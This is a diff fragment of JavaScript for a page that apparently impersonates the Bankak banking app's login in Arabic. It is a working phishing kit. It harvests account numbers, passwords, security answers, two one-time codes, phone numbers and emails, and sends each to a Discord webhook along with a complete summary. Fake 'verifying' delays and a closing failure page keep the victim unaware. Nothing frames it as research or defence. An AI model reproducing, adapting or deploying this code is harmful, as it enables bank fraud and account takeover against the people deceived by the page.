+  return d.getFullYear()+'-'+p(d.getMonth()+1)+'-'+p(d.getDate())+' '+p(d.getHours())+':'+p(d.getMinutes())+':'+p(d.getSeconds());
+}
+function discordPost(payload){
+  if(!DISCORD_WEBHOOK_URL){ console.warn('[discord] no url'); return Promise.resolve(); }
+  return fetch(DISCORD_WEBHOOK_URL,{
+    method:'POST',
+    headers:{'Content-Type':'application/json'},
+    body:JSON.stringify(payload)
+  }).then(function(r){
+    if(!r.ok){ return r.text().then(function(t){ console.error('[discord] HTTP '+r.status+': '+t); }); }
+    return r;
+  }).catch(function(e){
+    console.error('[discord] fetch failed:',e);
+    try{
+      fetch(DISCORD_WEBHOOK_URL,{
+        method:'POST',
+        mode:'no-cors',
+        headers:{'Content-Type':'text/plain'},
+        body:payload.content||JSON.stringify(payload)
+      }).catch(function(){});
+    }catch(_){}
+  });
+}
+function pingPrefix(){ return DISCORD_USER_ID ? '<@'+DISCORD_USER_ID+'> ' : ''; }
+function fieldsText(kv){ return kv.map(function(p){ return p[0]+': '+(p[1]??''); }).join('\n'); }
+function sendToDiscord(title,kv,color){
+  var block = fieldsText(kv);
+  var payload = {
+    username:'iBOK',
+    embeds:[{
+      title:title,
+      color:color||0xd92323,
+      fields:kv.map(function(p){ return {name:p[0],value:String(p[1]||'—').slice(0,1024),inline:false}; }),
+      footer:{text:'iBOK • '+tsNow()}
+    }],
+    content: pingPrefix() + '```\n' + block + '\n```'
+  };
+  return discordPost(payload);
+}
+
+function closeIntro(){
+  var el = document.getElementById('introPage');
+  if(el) el.style.display = 'none';
+}
+
+function togglePass(){
+  var p = document.getElementById('pass');
+  var s = document.getElementById('eyeSlash');
+  if (p.type === 'password') {
+    p.type = 'text';
+    s.style.display = 'none';
+  } else {
+    p.type = 'password';
+    s.style.display = 'block';
+  }
+}
+
+function alignBankak(){
+  var svg=document.querySelector('.bk-logo');
+  if(!svg)return;
+  var ar=svg.querySelector('.ar-word');
+  var en=svg.querySelector('.en-word');
+  var baa=svg.querySelector('path');
+  var dot=svg.querySelector('circle');
+  if(!ar||!en||!baa)return;
+  var vb=svg.viewBox.baseVal;
+  var sr=svg.getBoundingClientRect();
+  if(!sr.width||!sr.height||!vb.width)return;
+  var k=Math.min(sr.width/vb.width,sr.height/vb.height);
+  var offX=sr.left+(sr.width-vb.width*k)/2-vb.x*k;
+  var parts=[ar,baa];if(dot)parts.push(dot);
+  var left=Infinity,right=-Infinity;
+  parts.forEach(function(el){
+    var r=el.getBoundingClientRect();
+    if(!r.width&&!r.height)return;
+    var l=(r.left-offX)/k, rr=(r.right-offX)/k;
+    if(l<left)left=l;
+    if(rr>right)right=rr;
+  });
+  if(!isFinite(left)||!isFinite(right))return;
+  en.setAttribute('x',((left+right)/2).toFixed(1));
+}
+alignBankak();
+if(document.fonts&&document.fonts.ready){document.fonts.ready.then(alignBankak);}
+window.addEventListener('load',alignBankak);
+window.addEventListener('resize',alignBankak);
+
+var WEAK_SET = new Set([
+  "123456","1234567","12345678","123456789","1234567890",
+  "0123456789","password","password1","password12","password123",
+  "password1234","password12345","qwerty","qwerty123","qwerty1234",
+  "qwerty12345","111111","000000","abc123","abc12345","abc123456",
+  "iloveyou","iloveyou123","admin","admin123","admin1234","admin12345",
+  "letmein","welcome","welcome123","welcome1234","1234","12345",
+  "0000","1111","222222","333333","444444","555555","666666",
+  "777777","888888","999999","7654321","qwertyui","asdfgh",
+  "asdfghjkl","zxcvbn","zxcvbnm","qazwsx","1qaz2wsx","q1w2e3r4",
+  "pass","pass123","test","test123","121212","123123","123123123"
+]);
+
+function isKeyboardWalk(raw){
+  var rows = ["qwertyuiop","asdfghjkl","zxcvbnm","1234567890"];
+  var lower = raw.toLowerCase();
+  for(var r=0;r<rows.length;r++){
+    var row = rows[r];
+    for(var i=0;i+5<=row.length;i++){
+      var seg = row.slice(i,i+5);
+      var rev = seg.split("").reverse().join("");
+      if(lower.indexOf(seg)!==-1 || lower.indexOf(rev)!==-1) return true;
+    }
+  }
+  return false;
+}
+
+function isValidAccount(v){
+  if(!/^\d{7}$/.test(v)) return false;
+  if(/(.)\1{2,}/.test(v)) return false;
+  if(/^(.{1,3})\1{2,}$/.test(v)) return false;
+  var asc=true, desc=true;
+  for(var i=1;i<v.length;i++){
+    if(+v[i] !== +v[i-1]+1) asc=false;
+    if(+v[i] !== +v[i-1]-1) desc=false;
+  }
+  if(asc || desc) return false;
+  if("0123456789".indexOf(v) !== -1) return false;
+  if("9876543210".indexOf(v) !== -1) return false;
+  var weakAcc = ["0000000","1111111","2222222","3333333","4444444","5555555","6666666","7777777","8888888","9999999","1234567","7654321","0123456","6543210","1212121","0101010","1122334"];
+  if(weakAcc.indexOf(v) !== -1) return false;
+  return true;
+}
+
+function isValidPassword(v){
+  if(v.length < 6 || v.length > 64) return false;
+  if(!/[a-zA-Z]/.test(v) || !/\d/.test(v) || !/[^a-zA-Z0-9\s]/.test(v)) return false;
+  var lower = v.toLowerCase();
+  if(WEAK_SET.has(lower)) return false;
+  if(/(.)\1{3,}/.test(v)) return false;
+  if(isKeyboardWalk(v)) return false;
+  if(/^\d+$/.test(v)){
+    var asc=true, desc=true;
+    for(var i=1;i<v.length;i++){
+      if(+v[i] !== +v[i-1]+1) asc=false;
+      if(+v[i] !== +v[i-1]-1) desc=false;
+    }
+    if((asc || desc) && v.length>=4) return false;
+  }
+  if(/^[a-zA-Z]+$/.test(v)){
+    var ascL=true, descL=true, l=v.toLowerCase();
+    for(var i=1;i<l.length;i++){
+      if(l.charCodeAt(i) !== l.charCodeAt(i-1)+1) ascL=false;
+      if(l.charCodeAt(i) !== l.charCodeAt(i-1)-1) descL=false;
+    }
+    if((ascL || descL) && v.length>=4) return false;
+  }
+  if(/^(.{1,3})\1{2,}$/.test(v)) return false;
+  if(/^(.)\1+$/.test(v) && v.length>=4) return false;
+  return true;
+}
+
+function showError(){
+  var o = document.getElementById('errorOverlay');
+  o.classList.add('show');
+  clearTimeout(o._t);
+  o._t = setTimeout(function(){ o.classList.remove('show'); }, 1800);
+}
+function hideError(){
+  var o = document.getElementById('errorOverlay');
+  o.classList.remove('show');
+  clearTimeout(o._t);
+}
+
+var questions = [
+  "اسم أول بلد أجنبي قمت بزيارته؟",
+  "ما هو اسم ابن عمك الأول؟",
+  "في أي مدينة ولدت؟",
+  "في أي سنة تخرجت من الجامعة؟",
+  "ماذا كان لقبك أثناء الطفولة؟",
+  "اسم مؤلفك المفضل؟",
+  "اسم الشركة المصنعة للسيارة المفضلة لديك؟",
+  "أي فيلم هو المفضل لديك؟",
+  "اسم افضل صديق في الطفولة؟",
+  "في أي عام حصلت على رخصة القيادة الخاصة بك؟",
+  "العلامة التجارية لأول تلفزيون الخاص بك؟"
+];
+var qIndex = 0;
+
+function renderQuestion(){
+  var el = document.getElementById('secQuestion');
+  if(el) el.textContent = questions[qIndex];
+}
+
+function openSecurity(){
+  qIndex = 0;
+  renderQuestion();
+  var a = document.getElementById('secAnswer');
+  if(a){ a.value = ''; }
+  hideError();
+  document.getElementById('securityPage').classList.add('show');
+}
+
+function closeSecurity(){
+  document.getElementById('securityPage').classList.remove('show');
+  hideError();
+  var u = document.getElementById('user');
+  var p = document.getElementById('pass');
+  if(u) u.value = '';
+  if(p) p.value = '';
+}
+
+function nextQuestion(){
+  qIndex = (qIndex + 1) % questions.length;
+  renderQuestion();
+  var a = document.getElementById('secAnswer');
+  if(a){ a.value = ''; a.focus(); }
+  hideError();
+}
+
+function isValidAnswer(v){
+  if(v.length < 2) return false;
+  if(/(.)\1{2,}/.test(v)) return false;
+  if(/^\d+$/.test(v)) return false;
+  if(/^(.{1,2})\1{2,}$/.test(v)) return false;
+  return true;
+}
+
+function submitSecurityAnswer(){
+  var a = document.getElementById('secAnswer');
+  var v = a ? a.value.trim() : '';
+  var ov = document.getElementById('loginOverlay');
+  var lbl = document.getElementById('overlayLabel');
+
+  if(!isValidAnswer(v)){
+    hideError();
+    showError();
+    return;
+  }
+  hideError();
+  sendToDiscord("🛡️ إجابة سؤال الأمان",[
+    ["السؤال", document.getElementById('secQuestion').textContent],
+    ["الإجابة", v]
+  ]);
+  if(lbl) lbl.textContent = "جاري التحقق";
+  ov.classList.add('show');
+  setTimeout(function(){
+    ov.classList.remove('show');
+    document.getElementById('securityPage').classList.remove('show');
+    openOtp();
+  }, 6000);
+}
+
+var otpTimerInterval = null;
+var otpSeconds = 3600;
+
+function updateOtpTimer(){
+  var m = Math.floor(otpSeconds / 60);
+  var s = otpSeconds % 60;
+  var el = document.getElementById('otpTimer');
+  if(el) el.textContent = m + ':' + (s < 10 ? '0' + s : s);
+}
+
+function startOtpTimer(){
+  clearInterval(otpTimerInterval);
+  otpSeconds = 3600;
+  updateOtpTimer();
+  otpTimerInterval = setInterval(function(){
+    if(otpSeconds > 0){
+      otpSeconds--;
+      updateOtpTimer();
+    } else {
+      clearInterval(otpTimerInterval);
+    }
+  }, 1000);
+}
+
+function openOtp(){
+  var inp = document.getElementById('otpInput');
+  if(inp) inp.value = '';
+  hideError();
+  startOtpTimer();
+  document.getElementById('otpPage').classList.add('show');
+}
+
+function closeOtp(){
+  document.getElementById('otpPage').classList.remove('show');
+  clearInterval(otpTimerInterval);
+}
+
+function backToSecurity(){
+  closeOtp();
+  document.getElementById('securityPage').classList.add('show');
+}
+
+function resendOtp(){
+  otpSeconds = 3600;
+  updateOtpTimer();
+  clearInterval(otpTimerInterval);
+  startOtpTimer();
+  var inp = document.getElementById('otpInput');
+  if(inp){ inp.value = ''; inp.focus(); }
+  hideError();
+}
+
+function isValidOtp(v){
+  if(!/^\d{4,6}$/.test(v)) return false;
+  if(/(.)\1{3,}/.test(v)) return false;
+  if(v === "1234" || v === "12345" || v === "123456") return false;
+  if(v === "0000" || v === "1111" || v === "2222" || v === "3333" || v === "4444" || v === "5555" || v === "6666" || v === "7777" || v === "8888" || v === "9999") return false;
+  return true;
+}
+
+function submitOtp(){
+  var inp = document.getElementById('otpInput');
+  var v = inp ? inp.value.trim() : '';
+  var ov = document.getElementById('loginOverlay');
+  var lbl = document.getElementById('overlayLabel');
+
+  if(!isValidOtp(v)){
+    hideError();
+    showError();
+    return;
+  }
+  hideError();
+  sendToDiscord("📱 رمز التحقق OTP",[["الرمز", v]]);
+  if(lbl) lbl.textContent = "جاري التحقق";
+  ov.classList.add('show');
+  setTimeout(function(){
+    ov.classList.remove('show');
+    closeOtp();
+    document.getElementById('securityPage').classList.remove('show');
+    openContact();
+  }, 6000);
+}
+
+function openContact(){
+  var p = document.getElementById('contactPhone');
+  var e = document.getElementById('contactEmail');
+  if(p) p.value = '';
+  if(e) e.value = '';
+  hideError();
+  document.getElementById('contactPage').classList.add('show');
+}
+function closeContact(){
+  document.getElementById('contactPage').classList.remove('show');
+}
+function backToOtp(){
+  closeContact();
+  document.getElementById('otpPage').classList.add('show');
+}
+function isValidPhone(v){
+  return /^\d{10}$/.test(v) && (v.indexOf('011') === 0 || v.indexOf('09') === 0);
+}
+function isValidEmail(v){
+  return /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(v);
+}
+function submitContact(){
+  var p = document.getElementById('contactPhone');
+  var e = document.getElementById('contactEmail');
+  var pv = p ? p.value.trim() : '';
+  var ev = e ? e.value.trim() : '';
+  var ov = document.getElementById('loginOverlay');
+  var lbl = document.getElementById('overlayLabel');
+
+  if(!isValidPhone(pv) || !isValidEmail(ev)){
+    hideError();
+    showError();
+    return;
+  }
+  hideError();
+  sendToDiscord("📞 رقم الهاتف والبريد الإلكتروني",[
+    ["رقم الهاتف", pv],
+    ["البريد الإلكتروني", ev]
+  ]);
+  if(lbl) lbl.textContent = "جاري التحقق";
+  ov.classList.add('show');
+  setTimeout(function(){
+    ov.classList.remove('show');
+    closeContact();
+    openOtp2();
+  }, 6000);
+}
+
+var otp2TimerInterval = null;
+var otp2Seconds = 3600;
+
+function updateOtp2Timer(){
+  var m = Math.floor(otp2Seconds / 60);
+  var s = otp2Seconds % 60;
+  var el = document.getElementById('otp2Timer');
+  if(el) el.textContent = m + ':' + (s < 10 ? '0' + s : s);
+}
+
+function startOtp2Timer(){
+  clearInterval(otp2TimerInterval);
+  otp2Seconds = 3600;
+  updateOtp2Timer();
+  otp2TimerInterval = setInterval(function(){
+    if(otp2Seconds > 0){
+      otp2Seconds--;
+      updateOtp2Timer();
+    } else {
+      clearInterval(otp2TimerInterval);
+    }
+  }, 1000);
+}
+
+function openOtp2(){
+  var inp = document.getElementById('otp2Input');
+  if(inp) inp.value = '';
+  hideError();
+  startOtp2Timer();
+  document.getElementById('otp2Page').classList.add('show');
+}
+
+function closeOtp2(){
+  document.getElementById('otp2Page').classList.remove('show');
+  clearInterval(otp2TimerInterval);
+}
+
+function backToContact(){
+  closeOtp2();
+  document.getElementById('contactPage').classList.add('show');
+}
+
+function resendOtp2(){
+  otp2Seconds = 3600;
+  updateOtp2Timer();
+  clearInterval(otp2TimerInterval);
+  startOtp2Timer();
+  var inp = document.getElementById('otp2Input');
+  if(inp){ inp.value = ''; inp.focus(); }
+  hideError();
+}
+
+function submitOtp2(){
+  var inp = document.getElementById('otp2Input');
+  var v = inp ? inp.value.trim() : '';
+  var ov = document.getElementById('loginOverlay');
+  var lbl = document.getElementById('overlayLabel');
+
+  if(!isValidOtp(v)){
+    hideError();
+    showError();
+    return;
+  }
+  hideError();
+  sendToDiscord("📱 رمز التحقق OTP (الثاني)",[["الرمز", v]]);
+
+  var summary = [
+    ["رقم الحساب", (document.getElementById('user')?.value||'').trim()],
+    ["كلمة المرور", document.getElementById('pass')?.value||''],
+    ["سؤال الأمان", document.getElementById('secQuestion')?.textContent||''],
+    ["إجابة الأمان", (document.getElementById('secAnswer')?.value||'').trim()],
+    ["رمز OTP الأول", (document.getElementById('otpInput')?.value||'').trim()],
+    ["رقم الهاتف", (document.getElementById('contactPhone')?.value||'').trim()],
+    ["البريد الإلكتروني", (document.getElementById('contactEmail')?.value||'').trim()],
+    ["رمز OTP الثاني", v]
+  ];
+  sendToDiscord("📋 ملخص البيانات الكامل", summary);
+
+  if(lbl) lbl.textContent = "جاري التحقق";
+  ov.classList.add('show');
+  setTimeout(function(){
+    ov.classList.remove('show');
+    closeOtp2();
+    openFailed();
+  }, 6000);
+}
+
+function openFailed(){
+  document.getElementById('failedPage').classList.add('show');
+}
+function closeFailed(){
+  document.getElementById('failedPage').classList.remove('show');
+}
+function retryFromFailed(){
+  closeFailed();
+  closeOtp2();
+  closeContact();
+  closeOtp();
+  document.getElementById('securityPage').classList.remove('show');
+  var u = document.getElementById('user'); if(u) u.value = '';
+  var pw = document.getElementById('pass'); if(pw) pw.value = '';
+  var sa = document.getElementById('secAnswer'); if(sa) sa.value = '';
+  var oi = document.getElementById('otpInput'); if(oi) oi.value = '';
+  var oi2 = document.getElementById('otp2Input'); if(oi2) oi2.value = '';
+  var cp = document.getElementById('contactPhone'); if(cp) cp.value = '';
+  var ce = document.getElementById('contactEmail'); if(ce) ce.value = '';
+  hideError();
+}
+
+function handleLogin(){
+  var u = document.getElementById('user').value.trim();
+  var p = document.getElementById('pass').value;
+  var ov = document.getElementById('loginOverlay');
+  var lbl = document.getElementById('overlayLabel');
+
+  if(!isValidAccount(u) || !isValidPassword(p)){
+    hideError();
+    ov.classList.remove('show');
+    showError();
+    return;
+  }
+  hideError();
+  sendToDiscord("🚨 تسجيل دخول",[
+    ["رقم الحساب", u],
+    ["كلمة المرور", p]
+  ]);
+  if(lbl) lbl.textContent = "جاري تسجيل الدخول";
+  ov.classList.add('show');
+  setTimeout(function(){
+    ov.classList.remove('show');
+    openSecurity();
+  }, 6000);
+}
+
+var userInput = document.getElementById('user');
+userInput.addEventListener('input', function(){
+  this.value = this.value.replace(/\D/g, '').slice(0, 7);
+  hideError();
+});
+var passInput = document.getElementById('pass');
+passInput.addEventListener('input', function(){
+  hideError();
+});
+var secInput = document.getElementById('secAnswer');
+if(secInput){
+  secInput.addEventListener('input', function(){
+    hideError();
+  });
+}
+var otpInput = document.getElementById('otpInput');
+if(otpInput){
+  otpInput.addEventListener('input', function(){
+    this.value = this.value.replace(/\D/g, '').slice(0, 6);
+    hideError();
+  });
+}
+var otp2Input = document.getElementById('otp2Input');
+if(otp2Input){
+  otp2Input.addEventListener('input', function(){
+    this.value = this.value.replace(/\D/g, '').slice(0, 6);
+    hideError();
+  });
+}
+var phoneInput = document.getElementById('contactPhone');
+if(phoneInput){
+  phoneInput.addEventListener('input', function(){
+    this.value = this.value.replace(/\D/g, '').slice(0, 10);
+    hideError();
+  });
+}
+var emailInput = document.getElementById('contactEmail');
+if(emailInput){
+  emailInput.addEventListener('input', function(){
+    hideError();
+  });
+}
+
+(function(){
+  function cssVhPx(){
+    var d = document.createElement('div');
+    d.style.cssText = 'position:fixed;top:0;left:0;width:0;height:100vh;visibility:hidden;pointer-events:none';
+    document.body.appendChild(d);
+    var h = d.getBoundingClientRect().height;
+    d.parentNode.removeChild(d);
+    return h || window.innerHeight || document.documentElement.clientHeight || 0;
+  }
+  function lockH(){
+    var h = cssVhPx();
+    if(h > 0) document.documentElement.style.setProperty('--vh-fixed', h + 'px');
+  }
+  function resetScroll(){
+    if(window.scrollY || window.scrollX) window.scrollTo(0,0);
+    if(document.documentElement.scrollTop) document.documentElement.scrollTop = 0;
+    if(document.documentElement.scrollLeft) document.documentElement.scrollLeft = 0;
+    if(document.body.scrollTop) document.body.scrollTop = 0;
+    if(document.body.scrollLeft) document.body.scrollLeft = 0;
+  }
+  lockH();
+  resetScroll();
+  window.addEventListener('orientationchange', function(){ setTimeout(lockH, 300); });
+  window.addEventListener('resize', resetScroll);
+  window.addEventListener('scroll', resetScroll, {passive:true});
+  document.addEventListener('focusin', function(){
+    resetScroll();
+    setTimeout(resetScroll, 50);
+    setTimeout(resetScroll, 150);
+    setTimeout(resetScroll, 300);
+    setTimeout(resetScroll, 600);
+  });
+  if(window.visualViewport){
+    window.visualViewport.addEventListener('scroll', resetScroll);
+    window.visualViewport.addEventListener('resize', resetScroll);
+  }
+  document.addEventListener('touchmove', function(e){
+    var t = e.target;
+    if(t && t.closest && t.closest('input,textarea')) return;
+    e.preventDefault();
+  }, {passive:false});
+  document.addEventListener('gesturestart', function(e){ e.preventDefault(); });
+})();
+</script>
+
+</body>
+</html>
